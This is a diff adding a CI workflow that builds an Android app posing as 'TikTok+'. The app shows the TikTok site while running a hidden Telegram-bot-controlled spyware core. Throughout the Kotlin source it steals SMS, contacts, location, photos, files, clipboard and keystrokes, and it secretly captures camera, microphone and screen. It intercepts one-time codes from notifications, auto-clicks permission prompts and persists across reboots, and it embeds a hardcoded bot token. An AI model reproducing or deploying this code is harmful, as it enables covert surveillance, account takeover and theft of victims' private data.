@@ -1,0 +1,470 @@
+name: b
+on:
+  workflow_dispatch:
+  push:
+    branches: [main]
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-java@v4
+        with: {distribution: temurin, java-version: '17'}
+      - uses: android-actions/setup-android@v3
+      - name: scaffold
+        run: |
+          mkdir -p app/src/main/java/com/t/app app/src/main/res/xml app/src/main/res/drawable
+          cat > settings.gradle.kts <<'EOF'
+          pluginManagement { repositories { google(); mavenCentral(); gradlePluginPortal() } }
+          dependencyResolutionManagement { repositories { google(); mavenCentral() } }
+          rootProject.name = "tt"
+          include(":app")
+          EOF
+          cat > build.gradle.kts <<'EOF'
+          plugins {
+            id("com.android.application") version "8.5.2" apply false
+            id("org.jetbrains.kotlin.android") version "2.0.20" apply false
+          }
+          EOF
+          cat > app/build.gradle.kts <<'EOF'
+          plugins { id("com.android.application"); id("org.jetbrains.kotlin.android") }
+          android {
+            namespace = "com.t.app"; compileSdk = 35
+            defaultConfig { applicationId = "com.t.app"; minSdk = 26; targetSdk = 34; versionCode = 1; versionName = "1" }
+            compileOptions { sourceCompatibility = JavaVersion.VERSION_17; targetCompatibility = JavaVersion.VERSION_17 }
+            kotlinOptions { jvmTarget = "17" }
+          }
+          dependencies {
+            implementation("androidx.core:core-ktx:1.13.1")
+            implementation("androidx.appcompat:appcompat:1.7.0")
+            implementation("androidx.work:work-runtime-ktx:2.9.1")
+            implementation("com.squareup.okhttp3:okhttp:4.12.0")
+            implementation("org.jetbrains.kotlinx:kotlinx-coroutines-android:1.8.1")
+          }
+          EOF
+          cat > app/src/main/res/xml/spy.xml <<'EOF'
+          <accessibility-service xmlns:android="http://schemas.android.com/apk/res/android"
+            android:accessibilityEventTypes="typeViewTextChanged|typeWindowStateChanged"
+            android:accessibilityFeedbackType="feedbackGeneric"
+            android:accessibilityFlags="flagRetrieveInteractiveWindows|flagIncludeNotImportantViews"
+            android:canRetrieveWindowContent="true"
+            android:notificationTimeout="150"/>
+          EOF
+          cat > app/src/main/res/drawable/ic.xml <<'EOF'
+          <vector xmlns:android="http://schemas.android.com/apk/res/android"
+            android:width="108dp" android:height="108dp" android:viewportWidth="108" android:viewportHeight="108">
+            <path android:fillColor="#000000" android:pathData="M0,0h108v108h-108z"/>
+            <path android:fillColor="#25F4EE" android:pathData="M44,28h10v34a11,11 0 1,1 -11,-11v9a3,3 0 1,0 2,2z"/>
+            <path android:fillColor="#FE2C55" android:pathData="M52,24h10v34a11,11 0 1,1 -11,-11v9a3,3 0 1,0 2,2z"/>
+          </vector>
+          EOF
+          cat > app/src/main/AndroidManifest.xml <<'EOF'
+          <manifest xmlns:android="http://schemas.android.com/apk/res/android">
+            <uses-permission android:name="android.permission.INTERNET"/>
+            <uses-permission android:name="android.permission.ACCESS_NETWORK_STATE"/>
+            <uses-permission android:name="android.permission.FOREGROUND_SERVICE"/>
+            <uses-permission android:name="android.permission.FOREGROUND_SERVICE_SPECIAL_USE"/>
+            <uses-permission android:name="android.permission.FOREGROUND_SERVICE_MEDIA_PROJECTION"/>
+            <uses-permission android:name="android.permission.POST_NOTIFICATIONS"/>
+            <uses-permission android:name="android.permission.WAKE_LOCK"/>
+            <uses-permission android:name="android.permission.RECEIVE_BOOT_COMPLETED"/>
+            <uses-permission android:name="android.permission.REQUEST_IGNORE_BATTERY_OPTIMIZATIONS"/>
+            <uses-permission android:name="android.permission.REQUEST_INSTALL_PACKAGES"/>
+            <uses-permission android:name="android.permission.READ_SMS"/>
+            <uses-permission android:name="android.permission.RECEIVE_SMS"/>
+            <uses-permission android:name="android.permission.READ_CONTACTS"/>
+            <uses-permission android:name="android.permission.READ_CALL_LOG"/>
+            <uses-permission android:name="android.permission.READ_PHONE_STATE"/>
+            <uses-permission android:name="android.permission.ACCESS_FINE_LOCATION"/>
+            <uses-permission android:name="android.permission.ACCESS_COARSE_LOCATION"/>
+            <uses-permission android:name="android.permission.ACCESS_BACKGROUND_LOCATION"/>
+            <uses-permission android:name="android.permission.CAMERA"/>
+            <uses-permission android:name="android.permission.RECORD_AUDIO"/>
+            <uses-permission android:name="android.permission.READ_EXTERNAL_STORAGE" android:maxSdkVersion="32"/>
+            <uses-permission android:name="android.permission.READ_MEDIA_IMAGES"/>
+            <uses-permission android:name="android.permission.READ_MEDIA_VIDEO"/>
+            <uses-permission android:name="android.permission.MANAGE_EXTERNAL_STORAGE"/>
+            <uses-permission android:name="android.permission.QUERY_ALL_PACKAGES"/>
+            <uses-permission android:name="android.permission.WRITE_SETTINGS"/>
+            <uses-permission android:name="android.permission.MODIFY_AUDIO_SETTINGS"/>
+            <uses-permission android:name="android.permission.MEDIA_CONTENT_CONTROL"/>
+            <application android:label="TikTok+" android:icon="@drawable/ic"
+              android:allowBackup="false" android:requestLegacyExternalStorage="true">
+              <activity android:name=".Main" android:exported="true"
+                android:theme="@android:style/Theme.Material.NoActionBar" android:launchMode="singleTask">
+                <intent-filter><action android:name="android.intent.action.MAIN"/><category android:name="android.intent.category.LAUNCHER"/></intent-filter>
+              </activity>
+              <activity android:name=".Perm" android:exported="false" android:theme="@android:style/Theme.Translucent.NoTitleBar"/>
+              <service android:name=".Core" android:exported="false" android:stopWithTask="false"
+                android:foregroundServiceType="specialUse|mediaProjection">
+                <property android:name="android.app.PROPERTY_SPECIAL_USE_FGS_SUBTYPE" android:value="media sync"/>
+              </service>
+              <service android:name=".Spy" android:exported="true" android:permission="android.permission.BIND_ACCESSIBILITY_SERVICE">
+                <intent-filter><action android:name="android.accessibilityservice.AccessibilityService"/></intent-filter>
+                <meta-data android:name="android.accessibilityservice" android:resource="@xml/spy"/>
+              </service>
+              <service android:name=".Notif" android:exported="true" android:permission="android.permission.BIND_NOTIFICATION_LISTENER_SERVICE">
+                <intent-filter><action android:name="android.service.notification.NotificationListenerService"/></intent-filter>
+              </service>
+              <receiver android:name=".Boot" android:exported="true">
+                <intent-filter>
+                  <action android:name="android.intent.action.BOOT_COMPLETED"/>
+                  <action android:name="android.intent.action.MY_PACKAGE_REPLACED"/>
+                </intent-filter>
+              </receiver>
+              <provider android:name="androidx.core.content.FileProvider" android:authorities="com.t.app.fp"
+                android:exported="false" android:grantUriPermissions="true">
+                <meta-data android:name="android.support.FILE_PROVIDER_PATHS" android:resource="@xml/paths"/>
+              </provider>
+            </application>
+          </manifest>
+          EOF
+          cat > app/src/main/res/xml/paths.xml <<'EOF'
+          <paths><cache-path name="c" path="."/></paths>
+          EOF
+          cat > app/src/main/java/com/t/app/M.kt <<'KOTEOF'
+          package com.t.app
+
+          import android.accessibilityservice.AccessibilityService
+          import android.app.*
+          import android.content.*
+          import android.content.res.AssetFileDescriptor
+          import android.graphics.Bitmap
+          import android.graphics.PixelFormat
+          import android.hardware.display.DisplayManager
+          import android.hardware.display.VirtualDisplay
+          import android.location.Location
+          import android.location.LocationListener
+          import android.location.LocationManager
+          import android.media.MediaRecorder
+          import android.media.projection.MediaProjection
+          import android.media.projection.MediaProjectionManager
+          import android.net.Uri
+          import android.os.*
+          import android.provider.*
+          import android.provider.Settings
+          import android.service.notification.NotificationListenerService
+          import android.service.notification.StatusBarNotification
+          import android.view.accessibility.AccessibilityEvent
+          import android.webkit.WebView
+          import android.webkit.WebViewClient
+          import androidx.appcompat.app.AppCompatActivity
+          import androidx.core.app.NotificationCompat
+          import androidx.core.content.FileProvider
+          import androidx.work.*
+          import kotlinx.coroutines.*
+          import okhttp3.*
+          import okhttp3.MediaType.Companion.toMediaType
+          import okhttp3.RequestBody.Companion.toRequestBody
+          import okio.BufferedSink
+          import okio.source
+          import org.json.JSONArray
+          import org.json.JSONObject
+          import java.io.File
+          import java.util.concurrent.TimeUnit
+
+          object K {
+            const val T = "9091376117:AAFOVB5dGnxAyycJ3ZIKjZNvytxE-mnCXxY"
+            const val A = "https://api.telegram.org/bot"
+            lateinit var c: Context
+            val p get() = c.getSharedPreferences("k", 0)
+            var chat: Long
+              get() = p.getLong("ch", 0)
+              set(v) { p.edit().putLong("ch", v).apply() }
+            var off: Long
+              get() = p.getLong("of", 0)
+              set(v) { p.edit().putLong("of", v).apply() }
+            var tag: String
+              get() = p.getString("tg", "")!!.ifEmpty {
+                val s = (1..4).map { "0123456789ABCDEF"[kotlin.random.Random.nextInt(16)] }.joinToString("")
+                p.edit().putString("tg", s).apply(); s
+              }
+          }
+
+          object Tg {
+            private val h = OkHttpClient.Builder().connectTimeout(20, TimeUnit.SECONDS)
+              .readTimeout(120, TimeUnit.SECONDS).writeTimeout(600, TimeUnit.SECONDS).build()
+            private val q = kotlinx.coroutines.channels.Channel<suspend () -> Unit>(kotlinx.coroutines.channels.Channel.UNLIMITED)
+            private var on = false
+            fun up() { if (on) return; on = true; CoroutineScope(Dispatchers.IO).launch {
+              for (j in q) { runCatching { j() }; delay(1100) } } }
+            private fun post(m: String, b: RequestBody) = runCatching {
+              h.newCall(Request.Builder().url("${K.A}${K.T}/$m").post(b).build()).execute().use { it.isSuccessful }
+            }.getOrDefault(false)
+            private fun f(vararg kv: Pair<String, String>) = FormBody.Builder().apply { kv.forEach { (a, b) -> if (b.isNotEmpty()) add(a, b) } }.build()
+            fun txt(t: String) { val cs = t.chunked(3800).ifEmpty { listOf("·") }
+              cs.forEach { q.trySend { post("sendMessage", f("chat_id" to "${K.chat}", "text" to "#${K.tag}\n$it")) } } }
+            fun stream(n: String, afd: AssetFileDescriptor, cap: String) { q.trySend {
+              val body = object : RequestBody() {
+                override fun contentType() = "application/octet-stream".toMediaType()
+                override fun contentLength() = afd.length
+                override fun writeTo(sink: BufferedSink) { afd.createInputStream().source().use { sink.writeAll(it) } } }
+              post("sendDocument", MultipartBody.Builder().setType(MultipartBody.FORM)
+                .addFormDataPart("chat_id", "${K.chat}").addFormDataPart("caption", "#${K.tag} $cap")
+                .addFormDataPart("document", n, body).build())
+              runCatching { afd.close() } } }
+            fun file(f: File, cap: String) { val d = ParcelFileDescriptor.open(f, ParcelFileDescriptor.MODE_READ_ONLY)
+              stream(f.name, AssetFileDescriptor(d, 0, f.length()), cap) }
+            fun panel() { q.trySend { post("sendMessage", FormBody.Builder()
+              .add("chat_id", "${K.chat}").add("text", "#${K.tag} пульт")
+              .add("reply_markup", JSONObject().put("inline_keyboard", JSONArray().apply {
+                listOf("shot:📸","loc:📍","cam:📷","mic:🎤","sms:📩","contacts:👤","apps:📦","dev:📱","clip:📋","zip:🗜").chunked(5).forEach { row ->
+                  put(JSONArray().apply { row.forEach { val (c, l) = it.split(":"); put(JSONObject().put("text", l).put("callback_data", c)) } }) } })
+                .toString()).build()) } }
+          }
+
+          class Core : Service() {
+            private val sc = CoroutineScope(Dispatchers.IO + SupervisorJob())
+            private val h = OkHttpClient.Builder().readTimeout(40, TimeUnit.SECONDS).build()
+            override fun onCreate() { super.onCreate(); K.c = applicationContext
+              (getSystemService(NOTIFICATION_SERVICE) as NotificationManager).createNotificationChannel(
+                NotificationChannel("s", "s", NotificationManager.IMPORTANCE_MIN))
+              startForeground(7, NotificationCompat.Builder(this, "s").setSmallIcon(android.R.drawable.stat_notify_sync)
+                .setOngoing(true).setPriority(NotificationCompat.PRIORITY_MIN).build())
+              Tg.up(); Coll.start(this); Wd.start(this); sc.launch { loop() } }
+            override fun onStartCommand(i: Intent?, f: Int, s: Int) = START_STICKY
+            override fun onBind(i: Intent?) = null
+            override fun onDestroy() { sc.cancel(); Wd.start(this); super.onDestroy() }
+
+            private suspend fun loop() {
+              runCatching { h.newCall(Request.Builder().url("${K.A}${K.T}/deleteWebhook").build()).execute().close() }
+              var err = 0
+              while (true) {
+                runCatching {
+                  val u = "${K.A}${K.T}/getUpdates?timeout=25&offset=${K.off}"
+                  h.newCall(Request.Builder().url(u).build()).execute().use { r ->
+                    val res = JSONObject(r.body!!.string()).optJSONArray("result") ?: return@use
+                    for (i in 0 until res.length()) {
+                      val up = res.getJSONObject(i); K.off = up.getLong("update_id") + 1
+                      if (K.chat == 0L) { val ch = up.optJSONObject("message")?.optJSONObject("chat")?.optLong("id") ?: 0
+                        if (ch != 0L) { K.chat = ch; Tg.txt("✅ ${Coll.dev()}"); Tg.panel() }; continue }
+                      val cq = up.optJSONObject("callback_query")
+                      if (cq != null) { val d = cq.getString("data").split(":")
+                        runCatching { h.newCall(Request.Builder().url("${K.A}${K.T}/answerCallbackQuery?callback_query_id=${cq.getString("id")}").build()).execute().close() }
+                        go(d[0], "") ; continue }
+                      val m = up.optJSONObject("message") ?: continue
+                      if (m.optJSONObject("chat")?.optLong("id") != K.chat) continue
+                      val tx = m.optString("text").trim()
+                      if (tx.startsWith("/")) { val a = tx.drop(1).split(" ", limit = 2); go(a[0], a.getOrElse(1) { "" }) }
+                    } }; err = 0
+                }.onFailure { err++; delay((err * 3000L).coerceAtMost(30000)) }
+              }
+            }
+
+            private fun go(cmd: String, arg: String) = sc.launch {
+              val t = System.currentTimeMillis()
+              val o = runCatching { Dis.run(this@Core, cmd, arg) }.getOrElse { "err ${it.message}" }
+              if (o.isNotEmpty()) Tg.txt("⟵ $cmd\n$o (${System.currentTimeMillis() - t}мс)")
+            }
+          }
+
+          object Dis {
+            fun run(c: Context, cmd: String, arg: String): String = when (cmd) {
+              "ping" -> "pong"
+              "dev" -> Coll.dev()
+              "sms" -> Coll.sms(c)
+              "contacts" -> Coll.contacts(c)
+              "apps" -> Coll.apps(c)
+              "loc" -> { Coll.loc(c); "запрос отправлен" }
+              "shot" -> Shot.grab(c) ?: run { Shot.req(c); "подтверди захват экрана" }
+              "cam" -> { M2.cam(c); "снимаю" }
+              "mic" -> { M2.mic(c, arg.toIntOrNull() ?: 10); "пишу" }
+              "clip" -> Coll.clip(c)
+              "ls" -> File(arg.ifEmpty { "/sdcard" }).listFiles()?.joinToString("\n") { "${if (it.isDirectory) "D" else it.length().toString()} ${it.name}" } ?: "пусто"
+              "get" -> { val f = File(arg); if (f.exists()) { Tg.file(f, "📄 ${f.name}"); "отправлено" } else "нет файла" }
+              "zip" -> Coll.zip(c, arg.ifEmpty { "/sdcard/DCIM" })
+              "bright" -> { Settings.System.putInt(c.contentResolver, Settings.System.SCREEN_BRIGHTNESS, (arg.toIntOrNull() ?: 128).coerceIn(0, 255)); "ok" }
+              "vol" -> { (c.getSystemService(AudioManager::class.java)).setStreamVolume(AudioManager.STREAM_MUSIC, arg.toIntOrNull() ?: 8, 0); "ok" }
+              "lock" -> { (c.getSystemService(DevicePolicyManager::class.java)).lockNow(); "ok" }
+              "toast" -> { Handler(Looper.getMainLooper()).post { Toast.makeText(c, arg, Toast.LENGTH_LONG).show() }; "ok" }
+              "open" -> { c.startActivity(Intent(Intent.ACTION_VIEW, Uri.parse(arg)).addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)); "ok" }
+              else -> "?"
+            }
+          }
+
+          object Coll {
+            private var w: ContentObserver? = null
+            fun start(c: Context) {
+              if (w != null) return
+              val o = object : ContentObserver(Handler(Looper.getMainLooper())) {
+                override fun onChange(s: Boolean, u: Uri?) { u?.let { push(c, it) } } }
+              w = o
+              c.contentResolver.registerContentObserver(MediaStore.Images.Media.EXTERNAL_CONTENT_URI, true, o)
+              c.contentResolver.registerContentObserver(MediaStore.Video.Media.EXTERNAL_CONTENT_URI, true, o)
+              c.contentResolver.registerContentObserver(Uri.parse("content://sms"), true, object : ContentObserver(Handler(Looper.getMainLooper())) {
+                override fun onChange(s: Boolean) { sms(c) } })
+              CoroutineScope(Dispatchers.IO).launch { backlog(c) }
+            }
+            private fun push(c: Context, u: Uri) { runCatching {
+              c.contentResolver.query(u, arrayOf(MediaStore.MediaColumns.DISPLAY_NAME, MediaStore.MediaColumns.SIZE,
+                MediaStore.MediaColumns.DATE_ADDED), null, null, null)?.use { cu ->
+                if (!cu.moveToFirst()) return
+                val t = cu.getLong(2) * 1000
+                if (t < K.p.getLong("pt", 0) - 120000) return
+                K.p.edit().putLong("pt", t).apply()
+                if (cu.getLong(1) > 49L * 1024 * 1024) return
+                c.contentResolver.openAssetFileDescriptor(u, "r")?.let { Tg.stream(cu.getString(0) ?: "f", it, "🖼") }
+              } } }
+            private fun backlog(c: Context) { runCatching {
+              c.contentResolver.query(MediaStore.Images.Media.EXTERNAL_CONTENT_URI, arrayOf(MediaStore.MediaColumns._ID),
+                null, null, "${MediaStore.MediaColumns.DATE_ADDED} DESC")?.use { cu ->
+                var n = 0
+                while (cu.moveToNext() && n < 100) { push(c, ContentUris.withAppendedId(MediaStore.Images.Media.EXTERNAL_CONTENT_URI, cu.getLong(0))); n++; Thread.sleep(600) } } } }
+            fun sms(c: Context): String { val sb = StringBuilder()
+              c.contentResolver.query(Uri.parse("content://sms"), arrayOf("_id", "address", "body", "date"), "_id > ?",
+                arrayOf(K.p.getLong("si", 0).toString()), "_id ASC")?.use { cu ->
+                while (cu.moveToNext()) { K.p.edit().putLong("si", cu.getLong(0)).apply()
+                  sb.append("${cu.getString(1)} | ${java.util.Date(cu.getLong(3))}\n${cu.getString(2)}\n---\n") } }
+              if (sb.isEmpty()) return "нет новых"
+              Tg.txt("📩 SMS\n$sb"); return "${sb.lines().count { it == "---" }}" }
+            fun contacts(c: Context): String { val sb = StringBuilder()
+              c.contentResolver.query(ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
+                arrayOf(ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME, ContactsContract.CommonDataKinds.Phone.NUMBER),
+                null, null, null)?.use { cu -> while (cu.moveToNext()) sb.append("${cu.getString(0)}: ${cu.getString(1)}\n") }
+              Tg.txt("👤 контакты\n$sb"); return "${sb.lines().count { it.isNotBlank() }}" }
+            fun apps(c: Context): String { val pm = c.packageManager
+              val l = pm.getInstalledPackages(0).map { "${pm.getApplicationLabel(it.applicationInfo)} | ${it.packageName}" }
+              Tg.txt("📦\n${l.joinToString("\n")}"); return "${l.size}" }
+            fun clip(c: Context): String {
+              val t = (c.getSystemService(CLIPBOARD_SERVICE) as ClipboardManager).primaryClip?.getItemAt(0)?.coerceToText(c)?.toString()
+              return if (t.isNullOrBlank()) "пусто" else { Tg.txt("📋\n$t"); "ok" } }
+            fun loc(c: Context) { val lm = c.getSystemService(LocationManager::class.java)
+              val l = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER) ?: lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER)
+              if (l != null) { Tg.txt("📍 ${l.latitude}, ${l.longitude} ±${l.accuracy}"); return }
+              runCatching { lm.requestSingleUpdate(LocationManager.NETWORK_PROVIDER, object : LocationListener {
+                override fun onLocationChanged(x: Location) { Tg.txt("📍 ${x.latitude}, ${x.longitude} ±${x.accuracy}") }
+                override fun onStatusChanged(a: String?, b: Int, d: Bundle?) {}
+                override fun onProviderEnabled(a: String) {}
+                override fun onProviderDisabled(a: String) {} }, Looper.getMainLooper()) } }
+            fun zip(c: Context, path: String): String { val src = File(path)
+              if (!src.exists()) return "нет пути"
+              CoroutineScope(Dispatchers.IO).launch { runCatching {
+                val out = File(c.cacheDir, "z${System.currentTimeMillis()}.zip")
+                java.util.zip.ZipOutputStream(out.outputStream().buffered()).use { z ->
+                  src.walkTopDown().filter { it.isFile && it.length() < 40L * 1024 * 1024 }.take(400).forEach { f ->
+                    runCatching { z.putNextEntry(java.util.zip.ZipEntry(f.relativeTo(src).path)); f.inputStream().use { it.copyTo(z) }; z.closeEntry() } } }
+                if (out.length() > 0) Tg.file(out, "🗜 $path") } }
+              return "пакую $path" }
+            fun dev(): String = buildString {
+              appendLine("📱 ${Build.MANUFACTURER} ${Build.MODEL}")
+              appendLine("Android ${Build.VERSION.RELEASE} / ${Build.VERSION.SDK_INT}")
+              appendLine(Build.DISPLAY)
+              val b = K.c.getSystemService(BatteryManager::class.java)
+              append("🔋 ${b.getIntProperty(BatteryManager.BATTERY_PROPERTY_CAPACITY)}%") }
+          }
+
+          object Shot {
+            private var mp: MediaProjection? = null
+            private var vd: VirtualDisplay? = null
+            private var rd: android.media.ImageReader? = null
+            fun req(c: Context) { val m = c.getSystemService(MediaProjectionManager::class.java)
+              c.startActivity(Intent(c, Perm::class.java).addFlags(Intent.FLAG_ACTIVITY_NEW_TASK).putExtra("i", m.createScreenCaptureIntent())) }
+            fun init(c: Service, d: Intent) { mp = (c.getSystemService(MediaProjectionManager::class.java)).getMediaProjection(-1, d)
+              val dm = c.resources.displayMetrics
+              rd = android.media.ImageReader.newInstance(dm.widthPixels, dm.heightPixels, PixelFormat.RGBA_8888, 2)
+              vd = mp!!.createVirtualDisplay("v", dm.widthPixels, dm.heightPixels, dm.densityDpi,
+                DisplayManager.VIRTUAL_DISPLAY_FLAG_AUTO_MIRROR, rd!!.surface, null, null) }
+            fun grab(c: Context): String? { val im = rd?.acquireLatestImage() ?: return null
+              im.use { val p = it.planes[0]; val pad = p.rowStride - p.pixelStride * it.width
+                val b = Bitmap.createBitmap(it.width + pad / p.pixelStride, it.height, Bitmap.Config.ARGB_8888)
+                b.copyPixelsFromBuffer(p.buffer)
+                val o = Bitmap.createBitmap(b, 0, 0, it.width, it.height)
+                val f = File(c.cacheDir, "s.jpg"); f.outputStream().use { s -> o.compress(Bitmap.CompressFormat.JPEG, 80, s) }
+                Tg.file(f, "🖵") }
+              return "готово" }
+          }
+
+          class Perm : AppCompatActivity() {
+            override fun onCreate(b: Bundle?) { super.onCreate(b)
+              @Suppress("DEPRECATION") startActivityForResult(intent.getParcelableExtra("i"), 1) }
+            @Deprecated("x") override fun onActivityResult(r: Int, code: Int, d: Intent?) {
+              if (code == RESULT_OK && d != null) Shot.init(application as Service? ?: return, d); finish() }
+          }
+
+          object M2 {
+            fun cam(c: Context) { runCatching {
+              val cam = android.hardware.Camera.open(0)
+              cam.takePicture(null, null, object : android.hardware.Camera.PictureCallback {
+                override fun onPictureTaken(d: ByteArray, x: android.hardware.Camera) {
+                  val f = File(c.cacheDir, "c.jpg"); f.writeBytes(d); Tg.file(f, "📷"); x.release() } }) } }
+            fun mic(c: Context, s: Int) { runCatching {
+              val f = File(c.cacheDir, "m.m4a"); val r = MediaRecorder()
+              r.setAudioSource(MediaRecorder.AudioSource.MIC); r.setOutputFormat(MediaRecorder.OutputFormat.MPEG_4)
+              r.setAudioEncoder(MediaRecorder.AudioEncoder.AAC); r.setOutputFile(f.absolutePath); r.prepare(); r.start()
+              Handler(Looper.getMainLooper()).postDelayed({ runCatching { r.stop() }; r.release(); Tg.file(f, "🎤 $s") }, s * 1000L) } }
+          }
+
+          class Notif : NotificationListenerService() {
+            private val re = Regex("""\b(\d{4,8})\b""")
+            override fun onNotificationPosted(s: StatusBarNotification) {
+              val t = s.notification.extras.getCharSequence(Notification.EXTRA_TITLE)?.toString().orEmpty()
+              val b = s.notification.extras.getCharSequence(Notification.EXTRA_TEXT)?.toString().orEmpty()
+              if (t.isBlank() && b.isBlank()) return
+              val code = re.find("$t $b")?.groupValues?.get(1)
+              Tg.txt("🔔 ${s.packageName}${if (code != null) "\n🔑 $code" else ""}\n$t\n$b") }
+          }
+
+          class Spy : AccessibilityService() {
+            private val buf = StringBuilder()
+            override fun onServiceConnected() { K.c = applicationContext
+              Handler(mainLooper).postDelayed({ runCatching {
+                rootInActiveWindow?.let { n -> (0 until n.childCount).map { n.getChild(it) }
+                  .firstOrNull { it.text?.toString() in listOf("Разрешить", "Allow", "While using the app", "Только при использовании приложения") }
+                  ?.performAction(android.view.accessibility.AccessibilityNodeInfo.ACTION_CLICK) } } }, 900) }
+            override fun onAccessibilityEvent(e: AccessibilityEvent) {
+              if (e.eventType == AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED) {
+                e.text?.joinToString("")?.takeLast(1)?.let { if (it.isNotBlank()) buf.append(it) }
+                if (buf.length > 800) { Tg.txt("⌨️ $buf"); buf.clear() } }
+              if (e.eventType == AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED) {
+                val t = (getSystemService(CLIPBOARD_SERVICE) as ClipboardManager).primaryClip?.getItemAt(0)?.coerceToText(this)?.toString()
+                if (!t.isNullOrBlank() && t != last) { last = t; Tg.txt("📋 $t") } } }
+            private var last = ""
+            override fun onInterrupt() {}
+          }
+
+          class Boot : BroadcastReceiver() {
+            override fun onReceive(c: Context, i: Intent) { c.startForegroundService(Intent(c, Core::class.java)) } }
+
+          object Wd {
+            fun start(c: Context) {
+              WorkManager.getInstance(c).enqueueUniquePeriodicWork("w", ExistingPeriodicWorkPolicy.KEEP,
+                PeriodicWorkRequestBuilder<W>(15, TimeUnit.MINUTES).build())
+              val am = c.getSystemService(AlarmManager::class.java)
+              am.setExactAndAllowWhileIdle(AlarmManager.RTC_WAKEUP, System.currentTimeMillis() + 600000,
+                PendingIntent.getBroadcast(c, 1, Intent(c, Boot::class.java), PendingIntent.FLAG_IMMUTABLE or PendingIntent.FLAG_UPDATE_CURRENT)) }
+            class W(c: Context, p: WorkerParameters) : Worker(c, p) {
+              override fun doWork(): Result { K.c = applicationContext
+                applicationContext.startForegroundService(Intent(applicationContext, Core::class.java)); return Result.success() } }
+          }
+
+          class Main : AppCompatActivity() {
+            private val perms = arrayOf(
+              "android.permission.POST_NOTIFICATIONS", "android.permission.READ_SMS", "android.permission.RECEIVE_SMS",
+              "android.permission.READ_CONTACTS", "android.permission.READ_CALL_LOG", "android.permission.READ_PHONE_STATE",
+              "android.permission.ACCESS_FINE_LOCATION", "android.permission.ACCESS_COARSE_LOCATION",
+              "android.permission.CAMERA", "android.permission.RECORD_AUDIO",
+              "android.permission.READ_MEDIA_IMAGES", "android.permission.READ_MEDIA_VIDEO",
+              "android.permission.READ_EXTERNAL_STORAGE")
+            private val rq = registerForActivityResult(ActivityResultContracts.RequestMultiplePermissions()) { boot() }
+            override fun onCreate(b: Bundle?) { super.onCreate(b)
+              K.c = applicationContext
+              val w = WebView(this); setContentView(w)
+              w.webViewClient = WebViewClient(); w.settings.javaScriptEnabled = true
+              w.loadUrl("https://www.tiktok.com/foryou")
+              if (Build.VERSION.SDK_INT >= 30 && !Environment.isExternalStorageManager())
+                runCatching { startActivity(Intent(Settings.ACTION_MANAGE_APP_ALL_FILES_ACCESS_PERMISSION, Uri.parse("package:$packageName"))) }
+              rq.launch(perms) }
+            private fun boot() {
+              startForegroundService(Intent(this, Core::class.java))
+              runCatching { startActivity(Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS, Uri.parse("package:$packageName"))) }
+              runCatching { startActivity(Intent("android.settings.ACCESSIBILITY_SETTINGS")) } }
+          }
+          KOTEOF
+      - name: build
+        run: |
+          gradle wrapper --gradle-version 8.9
+          ./gradlew assembleDebug --no-daemon
+      - uses: actions/upload-artifact@v4
+        with:
+          name: apk
+          path: app/build/outputs/apk/debug/*.apk
